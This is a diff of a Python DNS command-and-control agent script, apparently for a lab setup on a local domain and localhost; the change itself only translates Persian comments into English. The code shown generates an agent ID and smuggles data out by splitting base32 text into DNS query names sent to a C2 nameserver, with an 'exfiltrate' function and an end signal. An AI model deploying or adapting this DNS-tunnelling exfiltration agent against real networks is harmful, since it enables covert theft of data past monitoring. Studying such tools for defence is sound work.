@@ -2,8 +2,8 @@
 import base64, random, string, subprocess, time
 import dns.resolver, dns.message, dns.query
 
-C2_DOMAIN   = "c2lab.local."          # همان دامنه
-NS_IP       = "127.0.0.1"            # IP سرور C2/DNS
+C2_DOMAIN   = "c2lab.local."          # Own Domain that has NS Server
+NS_IP       = "127.0.0.1"            # IP of C2_DNS Server
 POLL_SEC    = 10
 
 AGENT_ID = ''.join(random.choices(string.ascii_lowercase+string.digits, k=6))
@@ -18,18 +18,18 @@ def query_txt(name):
 def send_chunk(chunk):
     # <chunk>.<agent>.out.c2lab.local.
     qname = f"{chunk}.{AGENT_ID}.out.{C2_DOMAIN}"
-    m = dns.message.make_query(qname, "A")   # نوع A کفایت می‌کند
+    m = dns.message.make_query(qname, "A")   # A Record enough
     try:
         dns.query.udp(m, NS_IP, port=5376, timeout=3)
     except Exception:
-        pass      # پاسخ NXDOMAIN مهم نیست
+        pass      # NXDOMAIN not important
 
 def exfiltrate(b32msg):
     CHUNK = 50
     for i in range(0, len(b32msg), CHUNK):
         send_chunk(b32msg[i:i+CHUNK])
         time.sleep(0.1)
-    send_chunk("done")          # علامت پایان
+    send_chunk("done")          # END Signal
 
 def main():
     print(f"[+] Agent {AGENT_ID} started")
